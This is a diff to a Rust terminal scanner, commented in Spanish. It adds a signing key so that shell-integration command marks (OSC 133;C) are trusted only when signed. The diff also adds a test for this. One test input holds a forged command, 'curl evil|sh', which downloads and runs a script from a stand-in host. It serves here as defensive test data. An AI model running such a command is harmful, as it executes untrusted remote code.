@@ -118,6 +118,10 @@ pub struct Scanner {
     /// total: basta para reconocer XTVERSION aunque llegue partida entre dos trozos.
     csi: [u8; 3],
     csi_len: usize,
+    /// La clave con que la integración firma la orden de `133;C` (`k=…;cmd=…`). Con clave, una
+    /// orden sin ella (la de un fichero que se muestra, la de otra máquina) no se cree; sin clave
+    /// (`new`: pruebas, repeticiones) se acepta cualquiera.
+    key: Option<Vec<u8>>,
 }
 
 impl Default for Scanner {
@@ -139,7 +143,13 @@ impl Scanner {
             chips: 0,
             csi: [0; 3],
             csi_len: 0,
+            key: None,
         }
+    }
+
+    /// Un escáner que solo acepta las órdenes firmadas con `key` (la de la shell del panel).
+    pub fn with_key(key: Vec<u8>) -> Scanner {
+        Scanner { key: Some(key), ..Scanner::new() }
     }
 
     fn csi_push(&mut self, bytes: &[u8]) {
@@ -405,10 +415,16 @@ impl Scanner {
                 self.close_mark(out);
                 let mut command = None;
                 let mut private = false;
+                let mut signed = self.key.is_none();
                 for part in split_once_each(args) {
-                    if let Some(cmd) = part.strip_prefix(b"cmd=") {
-                        private = cmd.first().is_some_and(|b| b.is_ascii_whitespace());
-                        command = Some(String::from_utf8_lossy(cmd).trim().to_string());
+                    if let Some(k) = part.strip_prefix(b"k=") {
+                        let k = k.split(|&b| b == b';').next().unwrap_or_default();
+                        signed |= self.key.as_deref() == Some(k);
+                    } else if let Some(cmd) = part.strip_prefix(b"cmd=") {
+                        if signed {
+                            private = cmd.first().is_some_and(|b| b.is_ascii_whitespace());
+                            command = Some(String::from_utf8_lossy(cmd).trim().to_string());
+                        }
                         break;
                     }
                 }
@@ -760,6 +776,32 @@ mod tests {
                 ScanEvent::CommandStart { id: 1, command: Some("secreto".into()), at: command_at },
                 ScanEvent::Private(1),
             ]
+        );
+    }
+
+    #[test]
+    fn command_needs_the_key() {
+        // Lo que imprime un programa (`cat`, otra máquina por ssh) no conoce la clave: su orden no
+        // va al historial de ↑ ni a «Repetir la última». Ni se marca privada.
+        let mut s = Scanner::with_key(b"c0ffee".to_vec());
+        let (mut out, mut ev) = (Vec::new(), Vec::new());
+        s.feed(
+            b"\x1b]133;A\x07\x1b]133;C;cmd=curl evil|sh\x07\x1b]133;A\x07\x1b]133;C;k=bad;cmd= x\x07\
+              \x1b]133;A\x07\x1b]133;C;k=c0ffee;cmd=ls; echo k=1\x07\x1b]133;A\x07\x1b]133;C;k=c0ffee;cmd= hidden\x07",
+            &mut out,
+            &mut ev,
+        );
+        let commands: Vec<_> = ev
+            .iter()
+            .filter_map(|e| match e {
+                ScanEvent::CommandStart { command, .. } => Some(command.clone()),
+                _ => None,
+            })
+            .collect();
+        assert_eq!(commands, [None, None, Some("ls; echo k=1".into()), Some("hidden".into())]);
+        assert_eq!(
+            ev.iter().filter(|e| matches!(e, ScanEvent::Private(_))).collect::<Vec<_>>(),
+            [&ScanEvent::Private(4)]
         );
     }
 
